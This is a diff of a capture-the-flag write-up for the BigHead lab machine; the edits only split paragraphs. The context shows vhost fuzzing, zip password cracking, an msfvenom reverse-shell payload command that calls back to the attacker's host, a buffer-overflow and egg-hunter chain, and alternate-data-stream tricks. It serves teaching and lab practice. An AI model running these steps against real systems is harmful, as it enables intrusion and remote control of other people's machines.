@@ -36,7 +36,9 @@ PORT   STATE SERVICE VERSION
 80/tcp open  http    nginx 1.14.0
 ```
 
-A single nginx on 80, and the TTL on the ping reply sits near 128, which is the quiet Windows tell. One door usually means the box wants you to look harder at that one door rather than wider across many. So you start splitting hairs. The site calls itself bighead.htb, and the moment a site has a name like that, you go hunting for its relatives. Same IP, different names in the `Host` header, different sites served. Picture an apartment building with one street entrance but a wall of buzzers inside. The street door is port 80. The buzzers are virtual hosts, and `wfuzz` mashes every one.
+A single nginx on 80, and the TTL on the ping reply sits near 128, which is the quiet Windows tell. One door usually means the box wants you to look harder at that one door rather than wider across many. So you start splitting hairs.
+
+The site calls itself bighead.htb, and the moment a site has a name like that, you go hunting for its relatives. Same IP, different names in the `Host` header, different sites served. Picture an apartment building with one street entrance but a wall of buzzers inside. The street door is port 80. The buzzers are virtual hosts, and `wfuzz` mashes every one.
 
 ```
 $ wfuzz -u http://10.10.10.112 -H "Host: FUZZ.bighead.htb" \
@@ -64,7 +66,9 @@ $ john --wordlist=rockyou.txt zip.hash
 thepiedpiper89   (BHWS_Backup.zip)
 ```
 
-Git keeps every draft it ever held, so walking back through the commit history surfaces an older backup with its own weaker password, `bighead`, and between the two you have the compiled `BigheadWebSvr.exe` and its DLLs sitting on your own disk. This is the gift and the trap of writing your own server. A real product gets thousands of eyes and decades of hardening. A homemade one gets exactly the care its single author had time for, and now you are holding its guts in a debugger. Think of it like finding the architect's original blueprints in a dumpster behind the bank. You no longer have to feel for the weak wall in the dark. It is circled in red.
+Git keeps every draft it ever held, so walking back through the commit history surfaces an older backup with its own weaker password, `bighead`, and between the two you have the compiled `BigheadWebSvr.exe` and its DLLs sitting on your own disk. This is the gift and the trap of writing your own server. A real product gets thousands of eyes and decades of hardening.
+
+A homemade one gets exactly the care its single author had time for, and now you are holding its guts in a debugger. Think of it like finding the architect's original blueprints in a dumpster behind the bank. You no longer have to feel for the weak wall in the dark. It is circled in red.
 
 ## 0x03 · the strcpy with no seatbelt
 
@@ -90,7 +94,9 @@ $ msfvenom -p windows/shell_reverse_tcp LHOST=10.10.14.4 LPORT=443 \
 # then fire the HEAD overflow that lands on JMP ESP -> egg hunter
 ```
 
-The reverse shell itself stays bracketed on purpose. The whole point of the stage is that it is a self-contained backdoor, and a real one belongs in a lab and nowhere else. Fire the `HEAD` request last. It overflows the stack, lands on `JMP ESP`, runs the egg hunter, the hunter walks memory until it finds `ICBGICBG`, and execution falls into the shellcode that was waiting there the whole time. The shell can take up to fifteen minutes to call back, because the server hands connections to a pool. Patience is part of the exploit.
+The reverse shell itself stays bracketed on purpose. The whole point of the stage is that it is a self-contained backdoor, and a real one belongs in a lab and nowhere else. Fire the `HEAD` request last.
+
+It overflows the stack, lands on `JMP ESP`, runs the egg hunter, the hunter walks memory until it finds `ICBGICBG`, and execution falls into the shellcode that was waiting there the whole time. The shell can take up to fifteen minutes to call back, because the server hands connections to a pool. Patience is part of the exploit.
 
 ```
 $ nc -lvnp 443
@@ -145,7 +151,9 @@ The webshell stays bracketed for the same reason as always. A one-line PHP backd
 
 ## 0x07 · root, hiding inside another file
 
-You go to read `root.txt` and it is a fake, another troll. The real prize is buried, and the trail starts in a `keepass.config.xml` that points at a KeePass database. The database is not a normal file on disk. It is stored as an alternate data stream, a second hidden stream of bytes riding along on an innocent-looking file. NTFS lets any file carry extra streams that do not show in a normal listing and do not count against the visible size. Think of it like a book where chapter one is printed in plain ink, but a second whole story is written between the lines in invisible ink that only shows when you know to ask for it.
+You go to read `root.txt` and it is a fake, another troll. The real prize is buried, and the trail starts in a `keepass.config.xml` that points at a KeePass database. The database is not a normal file on disk. It is stored as an alternate data stream, a second hidden stream of bytes riding along on an innocent-looking file.
+
+NTFS lets any file carry extra streams that do not show in a normal listing and do not count against the visible size. Think of it like a book where chapter one is printed in plain ink, but a second whole story is written between the lines in invisible ink that only shows when you know to ask for it.
 
 You ask for it by stream name, copy the hidden database out, and pull it back over SMB to your own machine. Opening it needs both a master password and a keyfile, and the keyfile turns out to be `admin.png`, a picture sitting in the Administrator's Pictures folder. KeePass with a keyfile is a two-lock vault. You have one lock, the picture; the other is a password you still have to crack.
 
@@ -169,7 +177,9 @@ C:\> type \Users\Administrator\Pictures\admin.png:nothing-to-see
 
 The headline temptation is to file BigHead under exploit-dev showmanship, the egg hunter as a party trick you will never use at work. The buffer overflow specifics are genuinely a fossil. Nobody fronts a 2008-era hand-written C server in 2026, and modern compilers, stack canaries, and ASLR would have strangled this exact overflow in the crib. But step back and the real lesson is not the egg hunter at all. It is the decision to write your own web server.
 
-Every shortcut on this box traces to homemade infrastructure standing where a hardened, battle-tested one should have been. A custom server instead of a reviewed one, with its source and its bug published together. A homegrown auth check in a PHP file that includes any path you name. Secrets stuffed in the registry and a database hidden in a data stream, both of which felt clever and neither of which is a real boundary, only a disguise. Security through I-wrote-it-myself and security through nobody-will-look-there are the same bet, and the bet is that no attacker is curious. BigHead is the box that calls it.
+Every shortcut on this box traces to homemade infrastructure standing where a hardened, battle-tested one should have been. A custom server instead of a reviewed one, with its source and its bug published together. A homegrown auth check in a PHP file that includes any path you name.
+
+Secrets stuffed in the registry and a database hidden in a data stream, both of which felt clever and neither of which is a real boundary, only a disguise. Security through I-wrote-it-myself and security through nobody-will-look-there are the same bet, and the bet is that no attacker is curious. BigHead is the box that calls it.
 
 And keep the ADS in your pocket. A file hiding inside another file is not protection. It is a costume, and the moment someone knows the stream is there, the costume is off. The same goes for the registry password and the inside-joke endpoints. Obscurity buys you the time it takes a stranger to look in the obvious second place, and a determined stranger always looks.
 
